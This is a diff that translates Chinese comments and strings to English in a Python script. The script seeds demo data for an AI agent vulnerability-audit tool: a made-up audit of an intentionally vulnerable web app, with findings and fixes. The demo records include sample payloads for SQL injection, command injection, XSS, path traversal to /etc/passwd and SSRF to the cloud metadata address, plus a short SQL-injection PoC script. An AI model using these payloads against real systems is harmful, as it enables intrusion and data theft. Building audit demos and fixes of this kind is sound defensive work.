@@ -1,9 +1,9 @@
 #!/usr/bin/env python3
 """
-创建 Agent 审计任务演示数据
-用于生成 HTML 报告示例展示
+create Agent Audit task demo data
+used to generate HTML Report sample display
 
-运行方式:
+Operation mode:
 cd backend && python -m scripts.create_agent_demo_data
 """
 
@@ -14,7 +14,7 @@ import sys
 import os
 from datetime import datetime, timedelta, timezone
 
-# 添加backend目录到路径
+# addbackenddirectory to path
 sys.path.insert(0, os.path.dirname(os.path.dirname(os.path.abspath(__file__))))
 
 from sqlalchemy.ext.asyncio import create_async_engine, AsyncSession
@@ -31,13 +31,13 @@ from app.models.agent_task import (
 )
 
 
-# 演示数据配置
-DEMO_PROJECT_NAME = "VulnWebApp - 安全演示项目"
-DEMO_TASK_NAME = "智能漏洞挖掘审计 - 完整示例"
+# Demo data configuration
+DEMO_PROJECT_NAME = "VulnWebApp - Safety Demonstration Project"
+DEMO_TASK_NAME = "Intelligent vulnerability mining and auditing - Complete example"
 
 
 async def get_or_create_demo_project(db: AsyncSession, user_id: str) -> Project:
-    """获取或创建演示项目"""
+    """Get or create a demo project"""
     result = await db.execute(
         select(Project).where(Project.name == DEMO_PROJECT_NAME)
     )
@@ -46,7 +46,7 @@ async def get_or_create_demo_project(db: AsyncSession, user_id: str) -> Project:
     if not project:
         project = Project(
             name=DEMO_PROJECT_NAME,
-            description="用于演示 Agent 智能审计功能的示例 Web 应用项目，包含多种常见安全漏洞",
+            description="for demonstration Agent Examples of smart audit capabilities Web Application projects contain multiple common security vulnerabilities",
             source_type="zip",
             owner_id=user_id,
             is_active=True,
@@ -56,23 +56,23 @@ async def get_or_create_demo_project(db: AsyncSession, user_id: str) -> Project:
         )
         db.add(project)
         await db.flush()
-        print(f"✓ 创建演示项目: {project.name}")
+        print(f" Create demo project: {project.name}")
     else:
-        print(f"演示项目已存在: {project.name}")
+        print(f"Demo project already exists: {project.name}")
 
     return project
 
 
 async def create_agent_demo_task(db: AsyncSession, project: Project, user_id: str) -> AgentTask:
-    """创建 Agent 审计任务演示数据"""
+    """create Agent Audit task demo data"""
 
-    # 检查是否已存在
+    # Check if it already exists
     result = await db.execute(
         select(AgentTask).where(AgentTask.name == DEMO_TASK_NAME)
     )
     existing = result.scalars().first()
     if existing:
-        print(f"删除已存在的演示任务: {existing.id}")
+        print(f"Delete existing demo tasks: {existing.id}")
         await db.delete(existing)
         await db.flush()
 
@@ -80,74 +80,74 @@ async def create_agent_demo_task(db: AsyncSession, project: Project, user_id: st
     task_start = now - timedelta(minutes=15)
     task_end = now - timedelta(minutes=2)
 
-    # 创建 Agent 任务
+    # create Agent Task
     task = AgentTask(
         id=str(uuid.uuid4()),
         project_id=project.id,
         created_by=user_id,
         name=DEMO_TASK_NAME,
-        description="对 VulnWebApp 进行全面的安全漏洞扫描，包括 SQL 注入、XSS、命令注入等常见漏洞类型的检测与验证",
+        description="Yes VulnWebApp Conduct a comprehensive security vulnerability scan, including SQL injection,XSSDetection and verification of common vulnerability types such as command injection",
         task_type="agent_audit",
 
-        # 配置
+        # Configuration
         audit_scope={"include": ["**/*.py", "**/*.js", "**/*.html"], "exclude": ["tests/*", "node_modules/*"]},
         target_vulnerabilities=["sql_injection", "xss", "command_injection", "path_traversal", "ssrf", "hardcoded_secret"],
         verification_level="sandbox",
         branch_name="main",
         exclude_patterns=["*.test.py", "*.spec.js", "__pycache__/*"],
 
-        # LLM 配置
+        # LLM Configuration
         llm_config={"provider": "openai", "model": "gpt-4", "temperature": 0.1},
         agent_config={"max_depth": 3, "enable_verification": True, "enable_poc_generation": True},
         max_iterations=50,
         token_budget=100000,
         timeout_seconds=1800,
 
-        # 状态
+        # Status
         status=AgentTaskStatus.COMPLETED,
         current_phase=AgentTaskPhase.REPORTING,
-        current_step="报告生成完成",
+        current_step="Report generation completed",
 
-        # 进度统计
+        # progress statistics
         total_files=48,
         indexed_files=48,
         analyzed_files=48,
         total_chunks=156,
 
-        # Agent 统计
+        # Agent statistics
         total_iterations=32,
         tool_calls_count=87,
         tokens_used=45680,
 
-        # 发现统计
+        # Discover statistics
         findings_count=8,
         verified_count=6,
         false_positive_count=1,
 
-        # 严重程度统计
+        # Severity Statistics
         critical_count=2,
         high_count=3,
         medium_count=2,
         low_count=1,
 
-        # 评分
+        # Rating
         quality_score=72.5,
         security_score=35.8,
 
-        # 审计计划
+        # audit plan
         audit_plan={
             "phases": [
-                {"name": "代码索引", "description": "建立代码向量索引，支持语义检索"},
-                {"name": "入口点识别", "description": "识别用户输入入口点和敏感API"},
-                {"name": "漏洞模式匹配", "description": "基于已知漏洞模式进行检测"},
-                {"name": "数据流分析", "description": "追踪污点数据流，验证漏洞可达性"},
-                {"name": "沙箱验证", "description": "在隔离环境中验证漏洞可利用性"},
-                {"name": "PoC 生成", "description": "为已验证漏洞生成概念验证代码"},
+                {"name": "code index", "description": "Establish code vector index to support semantic retrieval"},
+                {"name": "Entry point identification", "description": "Identify user input entry points and sensitiveAPI"},
+                {"name": "Vulnerability pattern matching", "description": "Detection based on known vulnerability patterns"},
+                {"name": "data flow analysis", "description": "Track tainted data flow and verify vulnerability accessibility"},
+                {"name": "Sandbox verification", "description": "Verify vulnerability exploitability in an isolated environment"},
+                {"name": "PoC generate", "description": "Generate proof-of-concept code for verified vulnerabilities"},
             ],
-            "focus_areas": ["用户认证模块", "数据库查询接口", "文件上传功能", "API 端点"],
+            "focus_areas": ["User authentication module", "Database query interface", "File upload function", "API endpoint"],
         },
 
-        # 时间戳
+        # Timestamp
         created_at=task_start - timedelta(minutes=1),
         started_at=task_start,
         completed_at=task_end,
@@ -155,13 +155,13 @@ async def create_agent_demo_task(db: AsyncSession, project: Project, user_id: st
 
     db.add(task)
     await db.flush()
-    print(f"✓ 创建 Agent 任务: {task.id}")
+    print(f" create Agent Task: {task.id}")
 
     return task
 
 
 async def create_agent_events(db: AsyncSession, task: AgentTask) -> list:
-    """创建 Agent 事件流"""
+    """create Agent event stream"""
 
     events = []
     base_time = task.started_at
@@ -193,25 +193,25 @@ async def create_agent_events(db: AsyncSession, task: AgentTask) -> list:
         events.append(event)
         return event
 
-    # ========== 任务启动 ==========
+    # ========== Task start ==========
     add_event(
         AgentEventType.TASK_START,
-        "Agent 审计任务启动，开始智能漏洞挖掘",
+        "Agent The audit task is started and intelligent vulnerability mining begins.",
         metadata={"target_vulnerabilities": task.target_vulnerabilities},
         time_offset_seconds=0
     )
 
-    # ========== 规划阶段 ==========
+    # ========== planning stage ==========
     add_event(
         AgentEventType.PHASE_START,
-        "进入规划阶段 - 分析项目结构，制定审计策略",
+        "Entering the planning stage - Analyze project structure and formulate audit strategy",
         phase=AgentTaskPhase.PLANNING,
         time_offset_seconds=5
     )
 
     add_event(
         AgentEventType.THINKING,
-        "分析项目结构：检测到 Flask Web 应用框架，包含用户认证、数据库操作、文件处理等模块。重点关注 SQL 注入、XSS、命令注入等高危漏洞。",
+        "Analyze Project Structure: Detected Flask Web The application framework includes modules such as user authentication, database operations, and file processing. focus on SQL injection,XSS, command injection and other high-risk vulnerabilities.",
         phase=AgentTaskPhase.PLANNING,
         tokens_used=450,
         time_offset_seconds=10
@@ -219,7 +219,7 @@ async def create_agent_events(db: AsyncSession, task: AgentTask) -> list:
 
     add_event(
         AgentEventType.PLANNING,
-        "制定审计计划：1) 索引代码库 2) 识别入口点 3) 模式匹配检测 4) 数据流分析 5) 沙箱验证 6) 生成报告",
+        "Develop an audit plan:1) Index code base 2) Identify entry points 3) pattern match detection 4) data flow analysis 5) Sandbox verification 6) Generate report",
         phase=AgentTaskPhase.PLANNING,
         tokens_used=380,
         time_offset_seconds=15
@@ -227,22 +227,22 @@ async def create_agent_events(db: AsyncSession, task: AgentTask) -> list:
 
     add_event(
         AgentEventType.PHASE_COMPLETE,
-        "规划阶段完成，识别出 12 个高优先级检查点",
+        "The planning phase is completed and the 12 high priority checkpoint",
         phase=AgentTaskPhase.PLANNING,
         time_offset_seconds=20
     )
 
-    # ========== 索引阶段 ==========
+    # ========== indexing phase ==========
     add_event(
         AgentEventType.PHASE_START,
-        "进入索引阶段 - 构建代码向量索引",
+        "Entering the indexing stage - Build code vector index",
         phase=AgentTaskPhase.INDEXING,
         time_offset_seconds=25
     )
 
     add_event(
         AgentEventType.TOOL_CALL,
-        "调用 RAG 索引工具，处理源代码文件",
+        "call RAG Indexing tool for processing source code files",
         phase=AgentTaskPhase.INDEXING,
         tool_name="rag_index",
         tool_input={"paths": ["app/", "routes/", "models/", "utils/"], "chunk_size": 1500},
@@ -251,7 +251,7 @@ async def create_agent_events(db: AsyncSession, task: AgentTask) -> list:
 
     add_event(
         AgentEventType.RAG_RESULT,
-        "代码索引完成：48 个文件，156 个代码块，向量维度 1536",
+        "Code indexing completed:48 files,156 code blocks, vector dimensions 1536",
         phase=AgentTaskPhase.INDEXING,
         tool_name="rag_index",
         tool_output={"files_indexed": 48, "chunks_created": 156, "vector_dim": 1536},
@@ -261,23 +261,23 @@ async def create_agent_events(db: AsyncSession, task: AgentTask) -> list:
 
     add_event(
         AgentEventType.PHASE_COMPLETE,
-        "索引阶段完成",
+        "Indexing phase completed",
         phase=AgentTaskPhase.INDEXING,
         time_offset_seconds=50
     )
 
-    # ========== 分析阶段 ==========
+    # ========== analysis stage ==========
     add_event(
         AgentEventType.PHASE_START,
-        "进入分析阶段 - 执行漏洞检测",
+        "Entering the analysis stage - Perform vulnerability detection",
         phase=AgentTaskPhase.ANALYSIS,
         time_offset_seconds=55
     )
 
-    # SQL 注入检测
+    # SQL Injection detection
     add_event(
         AgentEventType.THINKING,
-        "开始检测 SQL 注入漏洞：搜索数据库查询相关代码，识别用户输入拼接到 SQL 语句的模式",
+        "Start testing SQL Injection vulnerability: Search the database to query related codes, identify user input and splice it into SQL statement pattern",
         phase=AgentTaskPhase.ANALYSIS,
         tokens_used=320,
         time_offset_seconds=60
@@ -285,7 +285,7 @@ async def create_agent_events(db: AsyncSession, task: AgentTask) -> list:
 
     add_event(
         AgentEventType.RAG_QUERY,
-        "语义检索：查找 SQL 查询和用户输入处理代码",
+        "Semantic retrieval: Find SQL Query and user input handling code",
         phase=AgentTaskPhase.ANALYSIS,
         tool_name="rag_search",
         tool_input={"query": "SQL query user input parameter database execute", "top_k": 10},
@@ -294,7 +294,7 @@ async def create_agent_events(db: AsyncSession, task: AgentTask) -> list:
 
     add_event(
         AgentEventType.TOOL_CALL,
-        "读取文件: app/routes/user.py",
+        "read file: app/routes/user.py",
         phase=AgentTaskPhase.ANALYSIS,
         tool_name="read_file",
         tool_input={"path": "app/routes/user.py", "start_line": 45, "end_line": 80},
@@ -303,16 +303,16 @@ async def create_agent_events(db: AsyncSession, task: AgentTask) -> list:
 
     add_event(
         AgentEventType.FINDING_NEW,
-        "发现 SQL 注入漏洞 [Critical]",
+        "discover SQL injection vulnerability [Critical]",
         phase=AgentTaskPhase.ANALYSIS,
         metadata={"vulnerability_type": "sql_injection", "severity": "critical", "file": "app/routes/user.py", "line": 52},
         time_offset_seconds=80
     )
 
-    # XSS 检测
+    # XSS Detection
     add_event(
         AgentEventType.THINKING,
-        "开始检测 XSS 漏洞：搜索 HTML 渲染和用户输入输出相关代码",
+        "Start testing XSS Vulnerabilities: Search HTML Rendering and user input and output related code",
         phase=AgentTaskPhase.ANALYSIS,
         tokens_used=280,
         time_offset_seconds=120
@@ -320,7 +320,7 @@ async def create_agent_events(db: AsyncSession, task: AgentTask) -> list:
 
     add_event(
         AgentEventType.TOOL_CALL,
-        "读取文件: app/templates/comment.html",
+        "read file: app/templates/comment.html",
         phase=AgentTaskPhase.ANALYSIS,
         tool_name="read_file",
         tool_input={"path": "app/templates/comment.html"},
@@ -329,16 +329,16 @@ async def create_agent_events(db: AsyncSession, task: AgentTask) -> list:
 
     add_event(
         AgentEventType.FINDING_NEW,
-        "发现存储型 XSS 漏洞 [High]",
+        "Discover storage type XSS loopholes [High]",
         phase=AgentTaskPhase.ANALYSIS,
         metadata={"vulnerability_type": "xss", "severity": "high", "file": "app/templates/comment.html", "line": 28},
         time_offset_seconds=145
     )
 
-    # 命令注入检测
+    # Command injection detection
     add_event(
         AgentEventType.RAG_QUERY,
-        "语义检索：查找系统命令执行相关代码",
+        "Semantic retrieval: Find code related to system command execution",
         phase=AgentTaskPhase.ANALYSIS,
         tool_name="rag_search",
         tool_input={"query": "os.system subprocess shell command execute", "top_k": 10},
@@ -347,16 +347,16 @@ async def create_agent_events(db: AsyncSession, task: AgentTask) -> list:
 
     add_event(
         AgentEventType.FINDING_NEW,
-        "发现命令注入漏洞 [Critical]",
+        "Command injection vulnerability discovered [Critical]",
         phase=AgentTaskPhase.ANALYSIS,
         metadata={"vulnerability_type": "command_injection", "severity": "critical", "file": "app/utils/backup.py", "line": 34},
         time_offset_seconds=210
     )
 
-    # 路径遍历检测
+    # Path traversal detection
     add_event(
         AgentEventType.TOOL_CALL,
-        "分析文件操作代码",
+        "Analyze file operation code",
         phase=AgentTaskPhase.ANALYSIS,
         tool_name="analyze_code",
         tool_input={"pattern": "file path user input", "scope": "app/routes/"},
@@ -365,25 +365,25 @@ async def create_agent_events(db: AsyncSession, task: AgentTask) -> list:
 
     add_event(
         AgentEventType.FINDING_NEW,
-        "发现路径遍历漏洞 [High]",
+        "Path traversal vulnerability discovered [High]",
         phase=AgentTaskPhase.ANALYSIS,
         metadata={"vulnerability_type": "path_traversal", "severity": "high", "file": "app/routes/download.py", "line": 18},
         time_offset_seconds=280
     )
 
-    # SSRF 检测
+    # SSRF Detection
     add_event(
         AgentEventType.FINDING_NEW,
-        "发现 SSRF 漏洞 [High]",
+        "discover SSRF loopholes [High]",
         phase=AgentTaskPhase.ANALYSIS,
         metadata={"vulnerability_type": "ssrf", "severity": "high", "file": "app/routes/proxy.py", "line": 42},
         time_offset_seconds=320
     )
 
-    # 硬编码密钥检测
+    # Hardcoded key detection
     add_event(
         AgentEventType.TOOL_CALL,
-        "扫描硬编码密钥和敏感信息",
+        "Scan for hardcoded keys and sensitive information",
         phase=AgentTaskPhase.ANALYSIS,
         tool_name="secret_scan",
         tool_input={"patterns": ["api_key", "password", "secret", "token"]},
@@ -392,7 +392,7 @@ async def create_agent_events(db: AsyncSession, task: AgentTask) -> list:
 
     add_event(
         AgentEventType.FINDING_NEW,
-        "发现硬编码 API 密钥 [Medium]",
+        "Hardcoded found API key [Medium]",
         phase=AgentTaskPhase.ANALYSIS,
         metadata={"vulnerability_type": "hardcoded_secret", "severity": "medium", "file": "app/config.py", "line": 15},
         time_offset_seconds=380
@@ -400,7 +400,7 @@ async def create_agent_events(db: AsyncSession, task: AgentTask) -> list:
 
     add_event(
         AgentEventType.FINDING_NEW,
-        "发现弱加密配置 [Medium]",
+        "Weak encryption configuration found [Medium]",
         phase=AgentTaskPhase.ANALYSIS,
         metadata={"vulnerability_type": "weak_crypto", "severity": "medium", "file": "app/utils/crypto.py", "line": 8},
         time_offset_seconds=400
@@ -408,7 +408,7 @@ async def create_agent_events(db: AsyncSession, task: AgentTask) -> list:
 
     add_event(
         AgentEventType.FINDING_NEW,
-        "发现调试模式未关闭 [Low]",
+        "Found that debug mode is not turned off [Low]",
         phase=AgentTaskPhase.ANALYSIS,
         metadata={"vulnerability_type": "security_misconfiguration", "severity": "low", "file": "app/__init__.py", "line": 25},
         time_offset_seconds=420
@@ -416,23 +416,23 @@ async def create_agent_events(db: AsyncSession, task: AgentTask) -> list:
 
     add_event(
         AgentEventType.PHASE_COMPLETE,
-        "分析阶段完成，发现 8 个潜在漏洞",
+        "The analysis phase is completed and it is found that 8 potential vulnerability",
         phase=AgentTaskPhase.ANALYSIS,
         time_offset_seconds=450
     )
 
-    # ========== 验证阶段 ==========
+    # ========== Verification phase ==========
     add_event(
         AgentEventType.PHASE_START,
-        "进入验证阶段 - 在沙箱环境中验证漏洞",
+        "Entering verification stage - Validate vulnerabilities in a sandbox environment",
         phase=AgentTaskPhase.VERIFICATION,
         time_offset_seconds=460
     )
 
-    # SQL 注入验证
+    # SQL Injection verification
     add_event(
         AgentEventType.SANDBOX_START,
-        "启动沙箱环境验证 SQL 注入漏洞",
+        "Start sandbox environment verification SQL injection vulnerability",
         phase=AgentTaskPhase.VERIFICATION,
         tool_name="sandbox",
         time_offset_seconds=470
@@ -440,7 +440,7 @@ async def create_agent_events(db: AsyncSession, task: AgentTask) -> list:
 
     add_event(
         AgentEventType.SANDBOX_EXEC,
-        "执行 SQL 注入 PoC：' OR '1'='1' --",
+        "execute SQL Inject PoC:' OR '1'='1' --",
         phase=AgentTaskPhase.VERIFICATION,
         tool_name="sandbox",
         tool_input={"payload": "' OR '1'='1' --", "target": "/api/user/search?name="},
@@ -449,7 +449,7 @@ async def create_agent_events(db: AsyncSession, task: AgentTask) -> list:
 
     add_event(
         AgentEventType.SANDBOX_RESULT,
-        "SQL 注入验证成功 - 成功绕过认证获取所有用户数据",
+        "SQL Injection verification successful - Successfully bypassed authentication to obtain all user data",
         phase=AgentTaskPhase.VERIFICATION,
         tool_name="sandbox",
         tool_output={"success": True, "response_code": 200, "data_leaked": True},
@@ -459,15 +459,15 @@ async def create_agent_events(db: AsyncSession, task: AgentTask) -> list:
 
     add_event(
         AgentEventType.FINDING_VERIFIED,
-        "SQL 注入漏洞已验证 [Critical]",
+        "SQL Injection vulnerability verified [Critical]",
         phase=AgentTaskPhase.VERIFICATION,
         time_offset_seconds=495
     )
 
-    # 命令注入验证
+    # Command injection verification
     add_event(
         AgentEventType.SANDBOX_EXEC,
-        "执行命令注入 PoC：; id; whoami",
+        "Execute command injection PoC:; id; whoami",
         phase=AgentTaskPhase.VERIFICATION,
         tool_name="sandbox",
         tool_input={"payload": "; id; whoami", "target": "/api/backup?filename="},
@@ -476,7 +476,7 @@ async def create_agent_events(db: AsyncSession, task: AgentTask) -> list:
 
     add_event(
         AgentEventType.SANDBOX_RESULT,
-        "命令注入验证成功 - 成功执行任意系统命令",
+        "Command injection verification successful - Successfully execute any system command",
         phase=AgentTaskPhase.VERIFICATION,
         tool_name="sandbox",
         tool_output={"success": True, "output": "uid=1000(www-data) gid=1000(www-data)"},
@@ -486,15 +486,15 @@ async def create_agent_events(db: AsyncSession, task: AgentTask) -> list:
 
     add_event(
         AgentEventType.FINDING_VERIFIED,
-        "命令注入漏洞已验证 [Critical]",
+        "Command injection vulnerability verified [Critical]",
         phase=AgentTaskPhase.VERIFICATION,
         time_offset_seconds=540
     )
 
-    # XSS 验证
+    # XSS Verify
     add_event(
         AgentEventType.SANDBOX_EXEC,
-        "执行 XSS PoC：<script>alert('XSS')</script>",
+        "execute XSS PoC:<script>alert('XSS')</script>",
         phase=AgentTaskPhase.VERIFICATION,
         tool_name="sandbox",
         tool_input={"payload": "<script>alert('XSS')</script>", "target": "/api/comment"},
@@ -503,15 +503,15 @@ async def create_agent_events(db: AsyncSession, task: AgentTask) -> list:
 
     add_event(
         AgentEventType.FINDING_VERIFIED,
-        "存储型 XSS 漏洞已验证 [High]",
+        "storage type XSS Vulnerability verified [High]",
         phase=AgentTaskPhase.VERIFICATION,
         time_offset_seconds=580
     )
 
-    # 路径遍历验证
+    # Path traversal verification
     add_event(
         AgentEventType.SANDBOX_EXEC,
-        "执行路径遍历 PoC：../../../etc/passwd",
+        "Execute path traversal PoC:../../../etc/passwd",
         phase=AgentTaskPhase.VERIFICATION,
         tool_name="sandbox",
         tool_input={"payload": "../../../etc/passwd", "target": "/api/download?file="},
@@ -520,15 +520,15 @@ async def create_agent_events(db: AsyncSession, task: AgentTask) -> list:
 
     add_event(
         AgentEventType.FINDING_VERIFIED,
-        "路径遍历漏洞已验证 [High]",
+        "Path traversal vulnerability verified [High]",
         phase=AgentTaskPhase.VERIFICATION,
         time_offset_seconds=620
     )
 
-    # SSRF 验证
+    # SSRF Verify
     add_event(
         AgentEventType.SANDBOX_EXEC,
-        "执行 SSRF PoC：http://169.254.169.254/latest/meta-data/",
+        "execute SSRF PoC:http://169.254.169.254/latest/meta-data/",
         phase=AgentTaskPhase.VERIFICATION,
         tool_name="sandbox",
         tool_input={"payload": "http://169.254.169.254/latest/meta-data/", "target": "/api/proxy?url="},
@@ -537,15 +537,15 @@ async def create_agent_events(db: AsyncSession, task: AgentTask) -> list:
 
     add_event(
         AgentEventType.FINDING_VERIFIED,
-        "SSRF 漏洞已验证 [High]",
+        "SSRF Vulnerability verified [High]",
         phase=AgentTaskPhase.VERIFICATION,
         time_offset_seconds=660
     )
 
-    # 误报排除
+    # False positive elimination
     add_event(
         AgentEventType.THINKING,
-        "验证硬编码密钥：检查是否为测试/示例配置",
+        "Verify hardcoded keys: check if it's a test/Example configuration",
         phase=AgentTaskPhase.VERIFICATION,
         tokens_used=180,
         time_offset_seconds=680
@@ -553,7 +553,7 @@ async def create_agent_events(db: AsyncSession, task: AgentTask) -> list:
 
     add_event(
         AgentEventType.FINDING_FALSE_POSITIVE,
-        "硬编码密钥为误报 - 该文件为示例配置模板",
+        "Hardcoded keys are false positives - This file configures the template for the example",
         phase=AgentTaskPhase.VERIFICATION,
         metadata={"reason": "File is example configuration template, not production code"},
         time_offset_seconds=700
@@ -561,22 +561,22 @@ async def create_agent_events(db: AsyncSession, task: AgentTask) -> list:
 
     add_event(
         AgentEventType.PHASE_COMPLETE,
-        "验证阶段完成：6 个漏洞已验证，1 个误报已排除",
+        "Verification phase completed:6 vulnerabilities have been verified,1 false positives eliminated",
         phase=AgentTaskPhase.VERIFICATION,
         time_offset_seconds=720
     )
 
-    # ========== 报告阶段 ==========
+    # ========== reporting stage ==========
     add_event(
         AgentEventType.PHASE_START,
-        "进入报告阶段 - 生成安全审计报告",
+        "Enter reporting stage - Generate security audit report",
         phase=AgentTaskPhase.REPORTING,
         time_offset_seconds=730
     )
 
     add_event(
         AgentEventType.TOOL_CALL,
-        "生成漏洞详情和修复建议",
+        "Generate vulnerability details and remediation recommendations",
         phase=AgentTaskPhase.REPORTING,
         tool_name="generate_report",
         tool_input={"format": "html", "include_poc": True, "include_fix": True},
@@ -585,22 +585,22 @@ async def create_agent_events(db: AsyncSession, task: AgentTask) -> list:
 
     add_event(
         AgentEventType.INFO,
-        "报告生成完成：包含 8 个发现、6 个已验证漏洞、详细修复建议和 PoC 代码",
+        "Report generation completed: Contains 8 a discovery,6 verified vulnerabilities, detailed remediation recommendations, and PoC code",
         phase=AgentTaskPhase.REPORTING,
         time_offset_seconds=760
     )
 
     add_event(
         AgentEventType.PHASE_COMPLETE,
-        "报告阶段完成",
+        "Reporting stage completed",
         phase=AgentTaskPhase.REPORTING,
         time_offset_seconds=770
     )
 
-    # ========== 任务完成 ==========
+    # ========== Mission accomplished ==========
     add_event(
         AgentEventType.TASK_COMPLETE,
-        "Agent 审计任务完成！发现 8 个安全问题，其中 2 个严重、3 个高危、2 个中危、1 个低危",
+        "Agent Audit task completed! discover 8 security issues, including 2 a serious,3 a high risk,2 A medium risk,1 low risk",
         metadata={
             "total_findings": 8,
             "verified": 6,
@@ -612,25 +612,25 @@ async def create_agent_events(db: AsyncSession, task: AgentTask) -> list:
         time_offset_seconds=780
     )
 
-    # 批量保存事件
+    # Save events in batches
     for event in events:
         db.add(event)
 
     await db.flush()
-    print(f"✓ 创建了 {len(events)} 个 Agent 事件")
+    print(f" Created {len(events)} a Agent event")
 
     return events
 
 
 async def create_agent_findings(db: AsyncSession, task: AgentTask) -> list:
-    """创建 Agent 发现的漏洞"""
+    """create Agent Vulnerabilities discovered"""
 
     findings_data = [
         {
             "vulnerability_type": VulnerabilityType.SQL_INJECTION,
             "severity": VulnerabilitySeverity.CRITICAL,
-            "title": "用户搜索接口存在 SQL 注入漏洞",
-            "description": "在 /api/user/search 接口中，用户输入的 name 参数直接拼接到 SQL 查询语句中，未经过任何过滤或参数化处理，攻击者可以通过构造恶意输入执行任意 SQL 语句。",
+            "title": "User search interface exists SQL injection vulnerability",
+            "description": "in /api/user/search In the interface, the user input name Parameters are spliced directly to SQL In the query statement, without any filtering or parameterization, the attacker can execute arbitrary actions by constructing malicious input. SQL statement.",
             "file_path": "app/routes/user.py",
             "line_start": 52,
             "line_end": 58,
@@ -638,60 +638,60 @@ async def create_agent_findings(db: AsyncSession, task: AgentTask) -> list:
             "code_snippet": '''@app.route('/api/user/search')
 def search_user():
     name = request.args.get('name', '')
-    # 危险：直接拼接用户输入到SQL语句
+    # Danger: Splicing user input directly intoSQLstatement
     query = f"SELECT * FROM users WHERE name LIKE '%{name}%'"
     result = db.execute(query)
     return jsonify(result.fetchall())''',
             "source": "request.args.get('name')",
             "sink": "db.execute(query)",
             "dataflow_path": [
-                {"step": 1, "location": "line 54", "description": "用户输入从 request.args.get() 获取"},
-                {"step": 2, "location": "line 56", "description": "用户输入直接拼接到 SQL 字符串"},
-                {"step": 3, "location": "line 57", "description": "拼接后的 SQL 被执行"},
+                {"step": 1, "location": "line 54", "description": "User input from request.args.get() get"},
+                {"step": 2, "location": "line 56", "description": "User input is spliced directly into SQL string"},
+                {"step": 3, "location": "line 57", "description": "spliced SQL be executed"},
             ],
             "status": FindingStatus.VERIFIED,
             "is_verified": True,
-            "verification_method": "沙箱验证 - 成功执行 SQL 注入攻击",
-            "verification_result": {"success": True, "payload": "' OR '1'='1' --", "impact": "绕过认证，获取所有用户数据"},
+            "verification_method": "Sandbox verification - successfully executed SQL injection attack",
+            "verification_result": {"success": True, "payload": "' OR '1'='1' --", "impact": "Bypass authentication and obtain all user data"},
             "has_poc": True,
             "poc_code": '''import requests
 
-# SQL 注入 PoC
+# SQL Inject PoC
 target_url = "http://target.com/api/user/search"
 
-# Payload: 绕过认证获取所有用户
+# Payload: Get all users by bypassing authentication
 payload = "' OR '1'='1' --"
 
 response = requests.get(target_url, params={"name": payload})
 print(f"Status: {response.status_code}")
 print(f"Data: {response.json()}")
 
-# 预期结果：返回所有用户数据，而非仅匹配搜索条件的用户''',
-            "poc_description": "通过在 name 参数中注入 SQL 语句，绕过查询条件获取数据库中所有用户信息",
+# Expected result: Return all user data, not just users matching the search criteria''',
+            "poc_description": "by in name Inject into parameters SQL statement, bypassing the query conditions to obtain all user information in the database",
             "poc_steps": [
-                "访问目标 URL: /api/user/search?name=' OR '1'='1' --",
-                "观察响应：应返回所有用户数据",
-                "进一步利用：可尝试 UNION 注入获取其他表数据",
+                "access target URL: /api/user/search?name=' OR '1'='1' --",
+                "Observe the response: all user data should be returned",
+                "Further Utilization: You can try UNION Inject to get data from other tables",
             ],
-            "suggestion": "使用参数化查询或 ORM 框架来防止 SQL 注入",
+            "suggestion": "Use parameterized queries or ORM frame to prevent SQL Inject",
             "fix_code": '''@app.route('/api/user/search')
 def search_user():
     name = request.args.get('name', '')
-    # 修复：使用参数化查询
+    # Fix: Use parameterized queries
     query = "SELECT * FROM users WHERE name LIKE :name"
     result = db.execute(query, {"name": f"%{name}%"})
     return jsonify(result.fetchall())''',
-            "fix_description": "使用 SQLAlchemy 的参数化查询功能，将用户输入作为参数传递，而非直接拼接到 SQL 语句中",
+            "fix_description": "Use SQLAlchemy Parameterized query function, user input is passed as parameters instead of directly spliced into SQL in the sentence",
             "references": [
                 {"type": "CWE", "id": "CWE-89", "url": "https://cwe.mitre.org/data/definitions/89.html"},
                 {"type": "OWASP", "id": "A03:2021", "url": "https://owasp.org/Top10/A03_2021-Injection/"},
             ],
-            "ai_explanation": "这是一个典型的 SQL 注入漏洞。代码直接将用户输入拼接到 SQL 查询字符串中，没有进行任何转义或参数化处理。攻击者可以通过特殊字符（如单引号）闭合原有的 SQL 语句，然后注入自己的 SQL 代码。",
+            "ai_explanation": "This is a typical SQL Injection vulnerabilities. The code directly splices user input into SQL There is no escaping or parameterization in the query string. An attacker can use special characters (such as single quotes) to close the original SQL statement, and then inject your own SQL code.",
             "ai_confidence": 0.98,
-            "xai_what": "SQL 注入是一种代码注入技术，攻击者通过在输入字段中插入恶意 SQL 代码来操纵数据库查询。",
-            "xai_why": "该漏洞存在是因为开发者直接将用户输入拼接到 SQL 语句中，没有使用参数化查询或进行输入验证。",
-            "xai_how": "攻击者可以在 name 参数中输入 ' OR '1'='1' -- 来绕过查询条件，或使用 UNION SELECT 来获取其他表的数据。",
-            "xai_impact": "攻击者可以：1) 绕过认证 2) 读取敏感数据 3) 修改或删除数据 4) 在某些情况下执行系统命令。",
+            "xai_what": "SQL Injection is a code injection technique in which an attacker inserts malicious SQL Code to manipulate database queries.",
+            "xai_why": "This vulnerability exists because developers directly splice user input into SQL In the statement, no parameterized query or input validation is used.",
+            "xai_how": "An attacker can name Enter parameters ' OR '1'='1' -- to bypass query conditions, or use UNION SELECT to get data from other tables.",
+            "xai_impact": "An attacker can:1) Bypass authentication 2) Read sensitive data 3) Modify or delete data 4) Execute system commands under certain circumstances.",
             "cvss_score": 9.8,
             "cvss_vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H",
             "tags": ["owasp-top10", "injection", "database", "authentication-bypass"],
@@ -699,78 +699,78 @@ def search_user():
         {
             "vulnerability_type": VulnerabilityType.COMMAND_INJECTION,
             "severity": VulnerabilitySeverity.CRITICAL,
-            "title": "备份功能存在命令注入漏洞",
-            "description": "在备份功能中，用户提供的文件名参数直接传递给 os.system() 函数执行，攻击者可以通过命令分隔符（如 ; 或 |）注入任意系统命令。",
+            "title": "There is a command injection vulnerability in the backup function",
+            "description": "In the backup function, the user-supplied filename parameter is passed directly to os.system() function execution, an attacker can pass the command delimiter (e.g. ; or |) to inject arbitrary system commands.",
             "file_path": "app/utils/backup.py",
             "line_start": 34,
             "line_end": 40,
             "function_name": "create_backup",
             "code_snippet": '''def create_backup(filename):
-    """创建备份文件"""
-    # 危险：直接将用户输入传递给系统命令
+    """Create backup file"""
+    # Danger: Passing user input directly to system commands
     backup_path = f"/backups/{filename}.tar.gz"
